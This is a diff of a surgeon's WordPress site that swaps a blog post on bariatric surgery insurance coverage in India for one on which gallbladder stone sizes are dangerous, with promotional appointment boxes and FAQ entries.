-<div class="kksr-stars-active" style="width: 0px;">
-            <div class="kksr-star" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-            <div class="kksr-star" style="padding-right: 5px">
-            
-
-<div class="kksr-icon" style="width: 24px; height: 24px;"></div>
-        </div>
-    </div>
-</div>
-                
-
-<div class="kksr-legend" style="font-size: 19.2px;">
-            <span class="kksr-muted">Rate this post</span>
-    </div>
-    </div>
-
-<p>Bariatric surgery has become one of the most effective treatments for people struggling with severe obesity and related health problems. However, one of the biggest questions patients ask before planning the procedure is: <strong>is bariatric surgery covered by insurance?</strong></p>
-
-
-
-<p>The answer is yes—but with conditions. In India, insurance companies have gradually started recognizing obesity as a serious medical condition rather than just a cosmetic concern. Because of this shift, <strong>bariatric surgery insurance coverage</strong> is now included in many health insurance policies. However, approval depends on factors like medical necessity, BMI level, and policy terms.</p>
-
-
-
-<p>If you are planning to undergo weight-loss surgery or consult a <strong><a href="/services/bariatric-surgeon-in-delhi/">Bariatric Surgeon in Delhi</a></strong>, it is important to understand how insurance works so you can avoid unexpected costs.</p>
-
-
-
-<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="UTF-8">
-  <title></title>
-  <style>
-    .pigmentation-cta-box {
-      background: linear-gradient(to right, #f3e5f5, #ffffff) !important;
-      padding: 45px 25px !important;
-      text-align: center !important;
-      border-radius: 18px !important;
-      box-shadow: 0 6px 18px rgba(0, 0, 0, 0.1) !important;
-      max-width: 720px !important;
-      margin: 50px auto !important;
-      font-family: 'Segoe UI', sans-serif !important;
-    }
-
-    .pigmentation-cta-title {
-      font-size: 30px !important;
-      color: #6a1b9a !important;
-      margin-bottom: 18px !important;
-      font-weight: bold !important;
-    }
-
-    .pigmentation-cta-text {
-      font-size: 19px !important;
-      color: #4a4a4a !important;
-      margin-bottom: 30px !important;
-      line-height: 1.7 !important;
-    }
-
-    .pigmentation-cta-button {
-      background-color: #8e24aa !important;
-      color: #ffffff !important;
-      text-decoration: none !important;
-      padding: 16px 36px !important;
-      border-radius: 8px !important;
-      font-size: 18px !important;
-      font-weight: 600 !important;
-      transition: background 0.3s ease-in-out !important;
-      display: inline-block !important;
-    }
-
-    .pigmentation-cta-button:hover {
-      background-color: #6a1b9a !important;
-    }
-  </style>
+            .cta-button {
+                padding: 12px 25px;
+            }
+        }
+    </style>
 </head>
 <body>
+    <div class="cta-container">
+        <div class="cta-content">
+            <h2 class="cta-heading">
+                <span class="word word-1" style="color: #fff;">Experience Advanced Gallbladder Stone Surgery With Dr. Pawanindra Lal!</span>
 
-  <div class="pigmentation-cta-box">
-    <h2 class="pigmentation-cta-title">Is Bariatric Surgery Covered by Insurance?</h2>
-    <p class="pigmentation-cta-text">
-    Is bariatric surgery covered by insurance? Learn about bariatric surgery insurance coverage, eligibility criteria, waiting periods, and health insurance options.
-    </p>
-    <a class="pigmentation-cta-button" href="/contact-us/" target="_blank">
-      Book Your Appointment Today
-    </a>
-  </div>
 
-</body>
-</html>
+            </h2>
+            <a href="/contact-us/" class="cta-button">Book An Appointment</a>
+        </div>
+    </div>
 
 
 
-<h2 class="wp-block-heading">Understanding Bariatric Surgery</h2>
+<h3 class="wp-block-heading">Conclusion</h3>
 
 
 
-<p>Bariatric surgery refers to a group of surgical procedures that help people lose weight by altering the digestive system. These surgeries either reduce the size of the stomach or change how food is absorbed in the body.</p>
+<p>Gallstones may be silent passengers for months or even years. But when they decide to cause trouble, size plays a significant role in how dangerous they become. So, when we ask, <strong>“Which size of gallbladder stone is dangerous?”</strong> the answer is: <strong>small ones can migrate and block ducts</strong>, <strong>medium ones cause inflammation</strong>, and <strong>larger ones increase cancer risk or chronic damage</strong>. In short, no size is innocent.</p>
 
 
 
-<p>It is not just a cosmetic procedure—it is a medically recommended treatment for obesity, especially when lifestyle changes like diet and exercise do not work.</p>
+<p>What matters is not just how big the stone is, but whether it’s <strong>moving, causing symptoms, or triggering inflammation</strong>. That’s why timely detection, risk assessment, and expert surgical evaluation are key. If you’re concerned about your gallstone size or symptoms, don’t wait for complications. Consult the <strong><a href="/">Dr. Pawanindra Lal</a></strong> for a proper evaluation and guidance.</p>
 
 
 
-<h3 class="wp-block-heading">Common Types of Bariatric Surgery</h3>
-
-
-
-<ul class="wp-block-list">
-<li>Gastric bypass surgery</li>
-
-
-
-<li>Sleeve gastrectomy</li>
-
-
-
-<li>Adjustable gastric banding</li>
-
-
-
-<li>Biliopancreatic diversion</li>
-</ul>
-
-
-
-<p>These procedures help in significant weight loss and also improve conditions such as diabetes, high blood pressure, and sleep apnea.</p>
-
-
-
-<h2 class="wp-block-heading">Is Bariatric Surgery Covered by Insurance in India?</h2>
-
-
-
-<p>Yes,  bariatric surgery is covered by insurance in India is no longer a confusing question. Most modern health insurance policies now provide coverage for bariatric surgery—but only when it is medically necessary.</p>
-
-
-
-<p>Insurance companies do not approve surgery for aesthetic or cosmetic weight loss. Instead, they consider it a treatment for serious health risks caused by obesity.</p>
-
-
-
-<p>So, while health insurance for bariatric surgery is available, it is not automatically granted. You must meet specific eligibility criteria.</p>
-
-
-
-<h2 class="wp-block-heading">Conditions for Bariatric Surgery Insurance Coverage</h2>
-
-
-
-<p>To qualify for <strong>bariatric surgery insurance coverage</strong>, you need to fulfill certain medical and policy-related conditions.</p>
-
-
-
-<h3 class="wp-block-heading">1. Body Mass Index (BMI)</h3>
-
-
-
-<ul class="wp-block-list">
-<li>BMI of 40 or higher</li>
-
-
-
-<li>BMI of 35 or higher with obesity-related conditions</li>
-</ul>
-
-
-
-<h3 class="wp-block-heading">2. Medical Necessity</h3>
-
-
-
-<p>Your doctor must confirm that:</p>
-
-
-
-<ul class="wp-block-list">
-<li>Surgery is required for your health</li>
-
-
-
-<li>Other weight-loss methods have failed</li>
-</ul>
-
-
-
-<h3 class="wp-block-heading">3. Age Criteria</h3>
-
-
-
-<ul class="wp-block-list">
-<li>Usually, the patient must be at least 18 years old</li>
-</ul>
-
-
-
-<h3 class="wp-block-heading">4. Proper Documentation</h3>
-
-
-
-<p>You must provide:</p>
-
-
-
-<ul class="wp-block-list">
-<li>Medical reports</li>
-
-
-
-<li>Diagnostic tests</li>
-
-
-
-<li>History of weight-loss attempts</li>
-</ul>
-
-
-
-<h2 class="wp-block-heading">Waiting Period for Insurance Coverage</h2>
-
-
-
-<p>Even if your policy includes <strong>bariatric surgery insurance coverage</strong>, you cannot claim it immediately.</p>
-
-
-
-<h3 class="wp-block-heading">Common Waiting Periods</h3>
-
-
-
-<ul class="wp-block-list">
-<li>Initial waiting period: Around 30 days</li>
-
-
-
-<li>Pre-existing diseases: 1–3 years</li>
-
-
-
-<li>Specific surgery waiting period: Up to 2–3 years</li>
-</ul>
-
-
-
-<p>This means planning is very important if you are considering surgery.</p>
-
-
-
-<h2 class="wp-block-heading">What is Not Covered?</h2>
-
-
-
-<p>Insurance policies have exclusions, and it is important to understand them clearly.</p>
-
-
-
-<h3 class="wp-block-heading">Common Exclusions Include:</h3>
-
-
-
-<ul class="wp-block-list">
-<li>Cosmetic weight-loss procedures</li>
-
-
-
-<li>Claims made during the waiting period</li>
-
-
-
-<li>Undisclosed pre-existing conditions</li>
-
-
-
-<li>Obesity caused by drugs or untreated hormonal disorders</li>
-</ul>
-
-
-
-<p>Procedures like <a href="https://en.wikipedia.org/wiki/Liposuction" target="_blank" rel="noopener">liposuction</a> are not covered because they are considered cosmetic.</p>
-
-
-
-<h2 class="wp-block-heading">Insurance Providers That Cover Bariatric Surgery</h2>
-
-
-
-<p>Several insurance companies and third-party administrators (TPAs) in India offer <strong>bariatric surgery insurance coverage</strong> under eligible policies.</p>
-
-
-
-<h3 class="wp-block-heading">Major Insurance Companies</h3>
-
-
-
-<ul class="wp-block-list">
-<li>Bajaj Allianz General Insurance Co Ltd</li>
-
-
-
-<li>Cholamandalam MS General Insurance Co Ltd</li>
-
-
-
-<li>Manipal Cigna Health Insurance Company</li>
-
-
-
-<li>Future Generali India Insurance Company Limited</li>
-
-
-
-<li>HDFC ERGO General Insurance Co Ltd</li>
-
-
-
-<li>IFFCO Tokyo General Insurance Co Ltd</li>
-
-
-
-<li>ICICI Lombard General Insurance Co Ltd</li>
-
-
-
-<li>Liberty Videocon General Insurance Company Limited</li>
-
-
-
-<li>Niva Bupa Health Insurance Company Ltd</li>
-
-
-
-<li>Reliance General Insurance Co Ltd</li>
-
-
-
-<li>Care Health Insurance Limited</li>
-
-
-
-<li>Royal Sundaram Alliance Insurance Co Ltd</li>
-
-
-
-<li>SBI General Insurance Company Limited</li>
-
-
-
-<li>TATA AIG General Insurance Co Ltd</li>
-
-
-
-<li>The New India Assurance Co Ltd</li>
-
-
-
-<li>The Oriental Insurance Co Ltd</li>
-
-
-
-<li>United India Insurance Co Ltd</li>
-
-
-
-<li>Universal Sompo General Insurance Co Ltd</li>
-</ul>
-
-
-
-<h3 class="wp-block-heading">TPAs (Third-Party Administrators)</h3>
-
-
-
-<ul class="wp-block-list">
-<li>VOLO Health Insurance TPA Limited</li>
-
-
-
-<li>Ericson TPA Healthcare Pvt Ltd</li>
-
-
-
-<li>Family Health Plan TPA Ltd</li>
-
-
-
-<li>Genins India TPA Ltd</li>
-
-
-
-<li>Good Health TPA Services Ltd</li>
-
-
-
-<li>Health India TPA Services Private Limited</li>
-
-
-
-<li>Health Insurance TPA Of India Ltd</li>
-
-
-
-<li>Heritage Health TPA Pvt Ltd</li>
-
-
-
-<li>Medi Assist India TPA Pvt Ltd</li>
-
-
-
-<li>Medicare TPA Services India Pvt Ltd</li>
-
-
-
-<li>Medsave Health Care TPA Ltd</li>
-
-
-
-<li>MD India Healthcare TPA Services Pvt Ltd</li>
-
-
-
-<li>Paramount Health Services TPA Pvt Ltd</li>
-
-
-
-<li>Park Mediclaim TPA Private Ltd</li>
-
-
-
-<li>Safeway TPA Services Pvt Ltd</li>
-
-
-
-<li>Spurthi Meditech TPA Solutions Pvt Ltd</li>
-
-
-
-<li>Sri Gokulam Health Services TPA Pvt Ltd</li>
-
-
-
-<li>Vidal Health TPA Private Limited</li>
-</ul>
-
-
-
-<h2 class="wp-block-heading">Cost of Bariatric Surgery and Insurance Benefits</h2>
-
-
-
-<p>The cost of bariatric surgery in India typically ranges from ₹2 lakh to ₹5 lakh or more, depending on the hospital and procedure.</p>
-
-
-
-<p>With health insurance for bariatric surgery, you can benefit in several ways:</p>
-
-
-
-<ul class="wp-block-list">
-<li>Reduced financial burden</li>
-
-
-
-<li>Access to better hospitals and surgeons</li>
-
-
-
-<li>Cashless treatment in network hospitals</li>
-
-
-
-<li>Lower out-of-pocket expenses</li>
-</ul>
-
-
-
-<h2 class="wp-block-heading">How to Get Insurance Approval</h2>
-
-
-
-<p>Getting approval for bariatric surgery requires proper planning.</p>
-
-
-
-<h3 class="wp-block-heading">Step-by-Step Process</h3>
-
-
-
-<h4 class="wp-block-heading">1. Choose the Right Policy</h4>
-
-
-
-<p>Make sure your insurance plan includes obesity treatment.</p>
-
-
-
-<h4 class="wp-block-heading">2. Consult a Specialist</h4>
-
-
-
-<p>A qualified expert like <strong><a href="/">Dr. Pawanindra Lal</a></strong> can evaluate your condition and guide you.</p>
-
-
-
-<h4 class="wp-block-heading">3. Gather Documents</h4>
-
-
-
-<p>Prepare:</p>
-
-
-
-<ul class="wp-block-list">
-<li>BMI records</li>
-
-
-
-<li>Medical reports</li>
-
-
-
-<li>Previous treatment history</li>
-</ul>
-
-
-
-<h4 class="wp-block-heading">4. Apply for Pre-Authorization</h4>
-
-
-
-<p>Inform your insurance provider before surgery and get approval.</p>
-
-
-
-<h4 class="wp-block-heading">5. Submit the Claim</h4>
-
-
-
-<p>Provide hospital bills and discharge summary after surgery.</p>
-
-
-
-<h2 class="wp-block-heading">Reasons Why Insurance Claims Get Rejected</h2>
-
-
-
-<p>Even if your policy includes coverage, claims can be denied due to:</p>
-
-
-
-<ul class="wp-block-list">
-<li>Lack of medical necessity</li>
-
-
-
-<li>BMI below the required level</li>
-
-
-
-<li>Incomplete documentation</li>
-
-
-
-<li>Policy exclusions</li>
-
-
-
-<li>Waiting period not completed</li>
-</ul>
-
-
-
-<h2 class="wp-block-heading">Tips to Choose the Right Insurance Plan</h2>
-
-
-
-<p>Before buying a policy, consider:</p>
-
-
-
-<ul class="wp-block-list">
-<li>Coverage for obesity treatment</li>
-
-
-
-<li>Waiting period duration</li>
-
-
-
-<li>Network hospitals</li>
-
-
-
-<li>Claim settlement ratio</li>
-
-
-
-<li>Exclusions and sub-limits</li>
-</ul>
-
-
-
-<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="UTF-8">
-  <title></title>
-  <style>
-    .pigmentation-cta-box {
-      background: linear-gradient(to right, #f3e5f5, #ffffff) !important;
-      padding: 45px 25px !important;
-      text-align: center !important;
-      border-radius: 18px !important;
-      box-shadow: 0 6px 18px rgba(0, 0, 0, 0.1) !important;
-      max-width: 720px !important;
-      margin: 50px auto !important;
-      font-family: 'Segoe UI', sans-serif !important;
-    }
-
-    .pigmentation-cta-title {
-      font-size: 30px !important;
-      color: #6a1b9a !important;
-      margin-bottom: 18px !important;
-      font-weight: bold !important;
-    }
-
-    .pigmentation-cta-text {
-      font-size: 19px !important;
-      color: #4a4a4a !important;
-      margin-bottom: 30px !important;
-      line-height: 1.7 !important;
-    }
-
-    .pigmentation-cta-button {
-      background-color: #8e24aa !important;
-      color: #ffffff !important;
-      text-decoration: none !important;
-      padding: 16px 36px !important;
-      border-radius: 8px !important;
-      font-size: 18px !important;
-      font-weight: 600 !important;
-      transition: background 0.3s ease-in-out !important;
-      display: inline-block !important;
-    }
-
-    .pigmentation-cta-button:hover {
-      background-color: #6a1b9a !important;
-    }
-  </style>
-</head>
-<body>
-
-  <div class="pigmentation-cta-box">
-    <h2 class="pigmentation-cta-title">Is Bariatric Surgery Covered by Insurance?</h2>
-    <p class="pigmentation-cta-text">
-    Is bariatric surgery covered by insurance? Learn about bariatric surgery insurance coverage, eligibility criteria, waiting periods, and health insurance options.
-    </p>
-    <a class="pigmentation-cta-button" href="/contact-us/" target="_blank">
-      Book Your Appointment Today
-    </a>
-  </div>
-
-</body>
-</html>
-
-
-
-<h2 class="wp-block-heading">Final Thoughts</h2>
-
-
-
-<p>So, is bariatric surgery covered by insurance? Yes, it is—but only when certain medical and policy conditions are met. In India, awareness about obesity as a serious health issue is growing, and insurance companies are adapting accordingly. This has made bariatric surgery insurance coverage more accessible than before.</p>
-
-
-
-<p>If you are considering surgery, consulting a qualified <strong><a href="/services/bariatric-surgeon-in-delhi/">Bariatric Surgeon in Delhi</a></strong> can help you understand your eligibility and guide you through the entire process.</p>
+<p>Early action can save you from long nights of pain, emergency room visits, and potentially life-threatening complications.</p>
 
 
 
@@ -1399,51 +1425,51 @@ class="post-2758 post type-post status-publish format-standard has-post-thumbnai
 
 <div id="rank-math-faq" class="rank-math-block">
 <div class="rank-math-list ">
-<div id="faq-question-1777458460844" class="rank-math-list-item">
-<h3 class="rank-math-question ">Is bariatric surgery covered by insurance?</h3>
+<div id="faq-question-1751524427465" class="rank-math-list-item">
+<h3 class="rank-math-question "><strong>Q1: What size of gallbladder stone is dangerous?</strong></h3>
 <div class="rank-math-answer ">
 
-<p>Yes, most health insurance policies cover it if it is medically necessary.</p>
+<p>Even stones as small as 2–4 mm can be dangerous if they move into the bile duct. Larger stones (&gt;15 mm) can lead to long-term complications like gallbladder wall damage or even rare malignancies.</p>
 
 </div>
 </div>
-<div id="faq-question-1777458476967" class="rank-math-list-item">
-<h3 class="rank-math-question ">What is the BMI requirement?</h3>
+<div id="faq-question-1751524445921" class="rank-math-list-item">
+<h3 class="rank-math-question "><strong>Q2: What is the maximum size of gallbladder stone in mm recorded?</strong></h3>
 <div class="rank-math-answer ">
 
-<p>Usually:<br />BMI ≥ 40, or<br />BMI ≥ 35 with health conditions</p>
+<p>Some stones have grown to over 100 mm (10 cm) in extreme, chronic cases, but stones above 20–25 mm are already considered large and potentially dangerous.</p>
 
 </div>
 </div>
-<div id="faq-question-1777458489753" class="rank-math-list-item">
-<h3 class="rank-math-question ">Does insurance cover the full cost?</h3>
+<div id="faq-question-1751524461513" class="rank-math-list-item">
+<h3 class="rank-math-question "><strong>Q3: Can small stones cause more trouble than big ones?</strong></h3>
 <div class="rank-math-answer ">
 
-<p>Not always. It depends on your policy and coverage limits.</p>
+<p>Yes. Small stones are more mobile and likely to slip into the common bile duct, leading to severe issues like pancreatitis or jaundice.</p>
 
 </div>
 </div>
-<div id="faq-question-1777458501284" class="rank-math-list-item">
-<h3 class="rank-math-question ">Is bariatric surgery considered cosmetic?</h3>
+<div id="faq-question-1751524484862" class="rank-math-list-item">
+<h3 class="rank-math-question "><strong>Q4: Does a large gallstone mean I have to undergo surgery?</strong></h3>
 <div class="rank-math-answer ">
 
-<p>No, when done for health reasons, it is a medical treatment.</p>
+<p>Not always—but in most cases, stones above 15–20 mm are removed to avoid long-term inflammation or complications. Your doctor may recommend surgery even if you are asymptomatic.</p>
 
 </div>
 </div>
-<div id="faq-question-1777458524618" class="rank-math-list-item">
-<h3 class="rank-math-question ">Can insurance claims be rejected?</h3>
+<div id="faq-question-1751524490441" class="rank-math-list-item">
+<h3 class="rank-math-question "><strong>Q5: Is it possible to shrink gallstones with medication?</strong></h3>
 <div class="rank-math-answer ">
 
-<p>Yes, if the eligibility criteria are not met or the documents are incomplete.</p>
+<p>Only certain small cholesterol stones may respond to bile acid therapy, but it&#8217;s a slow and often ineffective method. Most cases require surgical removal.</p>
 
 </div>
 </div>
-<div id="faq-question-1777458530274" class="rank-math-list-item">
-<h3 class="rank-math-question ">Should I consult a specialist before applying?</h3>
+<div id="faq-question-1751524507992" class="rank-math-list-item">
+<h3 class="rank-math-question "><strong>Q6: Are gallstones preventable?</strong></h3>
 <div class="rank-math-answer ">
 
-<p>Yes, consulting an expert like <strong><a href="/">Dr. Pawanindra Lal</a></strong> helps improve approval chances and ensures proper guidance.</p>
+<p>While genetics and age play a role, lifestyle changes like healthy eating, weight control, and regular activity significantly reduce your risk.</p>
 
 </div>
 </div>
@@ -1458,14 +1484,14 @@ class="post-2758 post type-post status-publish format-standard has-post-thumbnai
 </article><!-- #post-## -->
 
 <nav class="navigation post-navigation" aria-label="Posts">
-				<div class="nav-links"><div class="nav-previous"><a title="How to Prevent Hernia?  {Surgeon&#039;s Guide}" href="/how-to-prevent-hernia/" rel="prev"><span class="ast-left-arrow" aria-hidden="true">&larr;</span> Previous Post</a></div></div>
+				<div class="nav-links"><div class="nav-previous"><a title="Can Gallbladder Issues Cause Weight Gain? {Expert Advice}" href="/can-gallbladder-issues-cause-weight-gain/" rel="prev"><span class="ast-left-arrow" aria-hidden="true">&larr;</span> Previous Post</a></div><div class="nav-next"><a title="Long-term side effects of laparoscopic surgery {Surgeon&#039;s Guide}" href="/long-term-side-effects-of-laparoscopic-surgery/" rel="next">Next Post <span class="ast-right-arrow" aria-hidden="true">&rarr;</span></a></div></div>
 		</nav>		<div id="comments" class="comments-area comment-form-position-below ">
 	
 	
 	
 	
 		<div id="respond" class="comment-respond">
-		<h3 id="reply-title" class="comment-reply-title">Leave a Comment <small><a rel="nofollow" id="cancel-comment-reply-link" href="/is-bariatric-surgery-covered-by-insurance/#respond" style="display:none;">Cancel Reply</a></small></h3><form action="/wp-comments-post.php" method="post" id="ast-commentform" class="comment-form"><p class="comment-notes"><span id="email-notes">Your email address will not be published.</span> <span class="required-field-message">Required fields are marked <span class="required">*</span></span></p><div class="ast-row comment-textarea"><fieldset class="comment-form-comment"><legend class ="comment-form-legend"></legend><div class="comment-form-textarea ast-grid-common-col"><label for="comment" class="screen-reader-text">Type here..</label><textarea id="comment" name="comment" placeholder="Type here.." cols="45" rows="8" aria-required="true"></textarea></div></fieldset></div><div class="ast-comment-formwrap ast-row">
+		<h3 id="reply-title" class="comment-reply-title">Leave a Comment <small><a rel="nofollow" id="cancel-comment-reply-link" href="/which-size-of-gallbladder-stone-is-dangerous/#respond" style="display:none;">Cancel Reply</a></small></h3><form action="/wp-comments-post.php" method="post" id="ast-commentform" class="comment-form"><p class="comment-notes"><span id="email-notes">Your email address will not be published.</span> <span class="required-field-message">Required fields are marked <span class="required">*</span></span></p><div class="ast-row comment-textarea"><fieldset class="comment-form-comment"><legend class ="comment-form-legend"></legend><div class="comment-form-textarea ast-grid-common-col"><label for="comment" class="screen-reader-text">Type here..</label><textarea id="comment" name="comment" placeholder="Type here.." cols="45" rows="8" aria-required="true"></textarea></div></fieldset></div><div class="ast-comment-formwrap ast-row">
 			<p class="comment-form-author ast-grid-common-col ast-width-lg-33 ast-width-md-4 ast-float">
 				<label for="author" class="screen-reader-text">Name*</label>
 				<input id="author" name="author" type="text"
@@ -1489,7 +1515,7 @@ class="post-2758 post type-post status-publish format-standard has-post-thumbnai
 		</p>
 		</div>
 <p class="comment-form-cookies-consent"><input id="wp-comment-cookies-consent" name="wp-comment-cookies-consent" type="checkbox" value="yes" /> <label for="wp-comment-cookies-consent">Save my name, email, and website in this browser for the next time I comment.</label></p>
-<p class="form-submit"><input name="submit" type="submit" id="submit" class="submit" value="Post Comment &raquo;" /> <input type='hidden' name='comment_post_ID' value='2758' id='comment_post_ID' />
+<p class="form-submit"><input name="submit" type="submit" id="submit" class="submit" value="Post Comment &raquo;" /> <input type='hidden' name='comment_post_ID' value='2337' id='comment_post_ID' />
 <input type='hidden' name='comment_parent' id='comment_parent' value='0' />
 </p></form>	</div><!-- #respond -->
 	
@@ -1516,7 +1542,7 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 							<aside
 		class="footer-widget-area widget-area site-footer-focus-item footer-widget-area-inner" data-section="sidebar-widgets-footer-widget-3" aria-label="Footer Widget 3" role="region"		>
 			<section id="block-19" class="widget widget_block widget_media_image">
-<figure class="wp-block-image size-full is-resized"><img decoding="async" width="499" height="168" src="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png" alt="Dr. Pawanindra Lal Logo" class="wp-image-2198" style="width:241px;height:auto" srcset="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png 499w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-300x101.png 300w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-308x104.png 308w" sizes="(max-width: 499px) 100vw, 499px" /></figure>
+<figure class="wp-block-image size-full is-resized"><img loading="lazy" decoding="async" width="499" height="168" src="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png" alt="Dr. Pawanindra Lal Logo" class="wp-image-2198" style="width:241px;height:auto" srcset="/wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo.png 499w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-300x101.png 300w, /wp-content/uploads/2025/05/cropped-Dr.-Pawanindra-Lal-White-Logo-308x104.png 308w" sizes="(max-width: 499px) 100vw, 499px" /></figure>
 </section><section id="block-24" class="widget widget_block widget_text">
 <p></p>
 </section>		</aside>
@@ -1620,7 +1646,7 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 				
 		
 				<div class="pum-content popmake-content" tabindex="0">
-			<div class="wpforms-container " id="wpforms-66"><form id="wpforms-form-66" class="wpforms-validate wpforms-form wpforms-ajax-form" data-formid="66" method="post" enctype="multipart/form-data" action="/is-bariatric-surgery-covered-by-insurance/" data-token="4d825f12ebbdbaac3344f2bb1022fce2" data-token-time="1778559771"><noscript class="wpforms-error-noscript">Please enable JavaScript in your browser to complete this form.</noscript><div class="wpforms-field-container"><div id="wpforms-66-field_5-container" class="wpforms-field wpforms-field-name" data-field-id="5"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_5">Name <span class="wpforms-required-label">*</span></label><input type="text" id="wpforms-66-field_5" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][5]" placeholder="Name" required></div><div id="wpforms-66-field_1-container" class="wpforms-field wpforms-field-email" data-field-id="1"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_1">Email <span class="wpforms-required-label">*</span></label><input type="email" id="wpforms-66-field_1" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][1]" placeholder="Email" spellcheck="false" required></div><div id="wpforms-66-field_7-container" class="wpforms-field wpforms-field-number" data-field-id="7"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_7">Phone <span class="wpforms-required-label">*</span></label><input type="number" id="wpforms-66-field_7" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][7]" placeholder="Phone" step="any" required></div><div id="wpforms-66-field_2-container" class="wpforms-field wpforms-field-textarea" data-field-id="2"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_2">Comment or Message <span class="wpforms-required-label">*</span></label><textarea id="wpforms-66-field_2" class="wpforms-field-medium wpforms-field-required" name="wpforms[fields][2]" placeholder="Message" required></textarea></div></div><!-- .wpforms-field-container --><div class="wpforms-submit-container" ><input type="hidden" name="wpforms[id]" value="66"><input type="hidden" name="page_title" value="Is Bariatric Surgery Covered by Insurance? {2026 Guide}"><input type="hidden" name="page_url" value="https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/"><input type="hidden" name="url_referer" value=""><input type="hidden" name="page_id" value="2758"><input type="hidden" name="wpforms[post_id]" value="2758"><button type="submit" name="wpforms[submit]" id="wpforms-submit-66" class="wpforms-submit" data-alt-text="Sending..." data-submit-text="Submit" aria-live="assertive" value="wpforms-submit">Submit</button><img src="/wp-content/plugins/wpforms-lite/assets/images/submit-spin.svg" class="wpforms-submit-spinner" style="display: none;" width="26" height="26" alt="Loading"></div></form></div>  <!-- .wpforms-container -->
+			<div class="wpforms-container " id="wpforms-66"><form id="wpforms-form-66" class="wpforms-validate wpforms-form wpforms-ajax-form" data-formid="66" method="post" enctype="multipart/form-data" action="/which-size-of-gallbladder-stone-is-dangerous/" data-token="e836d0e8f11174f5188bca23b38f16ba" data-token-time="1783904806"><noscript class="wpforms-error-noscript">Please enable JavaScript in your browser to complete this form.</noscript><div class="wpforms-field-container"><div id="wpforms-66-field_5-container" class="wpforms-field wpforms-field-name" data-field-id="5"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_5">Name <span class="wpforms-required-label">*</span></label><input type="text" id="wpforms-66-field_5" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][5]" placeholder="Name" required></div><div id="wpforms-66-field_1-container" class="wpforms-field wpforms-field-email" data-field-id="1"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_1">Email <span class="wpforms-required-label">*</span></label><input type="email" id="wpforms-66-field_1" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][1]" placeholder="Email" spellcheck="false" required></div><div id="wpforms-66-field_7-container" class="wpforms-field wpforms-field-number" data-field-id="7"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_7">Phone <span class="wpforms-required-label">*</span></label><input type="number" id="wpforms-66-field_7" class="wpforms-field-large wpforms-field-required" name="wpforms[fields][7]" placeholder="Phone" step="any" required></div><div id="wpforms-66-field_2-container" class="wpforms-field wpforms-field-textarea" data-field-id="2"><label class="wpforms-field-label wpforms-label-hide" for="wpforms-66-field_2">Comment or Message <span class="wpforms-required-label">*</span></label><textarea id="wpforms-66-field_2" class="wpforms-field-medium wpforms-field-required" name="wpforms[fields][2]" placeholder="Message" required></textarea></div></div><!-- .wpforms-field-container --><div class="dpdp-consent-wrap"><label class="dpdp-consent-label" for="dpdp-consent-1"><input type="checkbox" id="dpdp-consent-1" name="dpdp_consent" class="dpdp-consent-checkbox" required /><span>I consent to the processing of my personal data for this enquiry in accordance with the <a href="/privacy-policy/" target="_blank" rel="noopener">Privacy Policy</a> (DPDP Act, 2023).</span></label></div><div class="wpforms-submit-container" ><input type="hidden" name="wpforms[id]" value="66"><input type="hidden" name="page_title" value="Which Size of Gallbladder Stone Is Dangerous?"><input type="hidden" name="page_url" value="https://pawanindralal.com/which-size-of-gallbladder-stone-is-dangerous/"><input type="hidden" name="url_referer" value=""><input type="hidden" name="page_id" value="2337"><input type="hidden" name="wpforms[post_id]" value="2337"><button type="submit" name="wpforms[submit]" id="wpforms-submit-66" class="wpforms-submit" data-alt-text="Sending..." data-submit-text="Submit" aria-live="assertive" value="wpforms-submit">Submit</button><img src="/wp-content/plugins/wpforms-lite/assets/images/submit-spin.svg" class="wpforms-submit-spinner" style="display: none;" width="26" height="26" alt="Loading"></div></form></div>  <!-- .wpforms-container -->
 		</div>
 
 				
@@ -1656,13 +1682,13 @@ class="site-footer" id="colophon" itemtype="https://schema.org/WPFooter" itemsco
 					document.addEventListener( event, lazyloadRunObserver );
 				} );
 			</script>
-			<link rel='stylesheet' id='wpforms-classic-base-css' href='/wp-content/plugins/wpforms-lite/assets/css/frontend/classic/wpforms-base.min.css?ver=1.10.0.4' media='all' />
+			<link rel='stylesheet' id='wpforms-classic-base-css' href='/wp-content/plugins/wpforms-lite/assets/css/frontend/classic/wpforms-base.min.css?ver=1.10.2.1' media='all' />
 <script src="/wp-includes/js/comment-reply.min.js?ver=6.8.5" id="comment-reply-js" async data-wp-strategy="async"></script>
 <script id="astra-theme-js-js-extra">
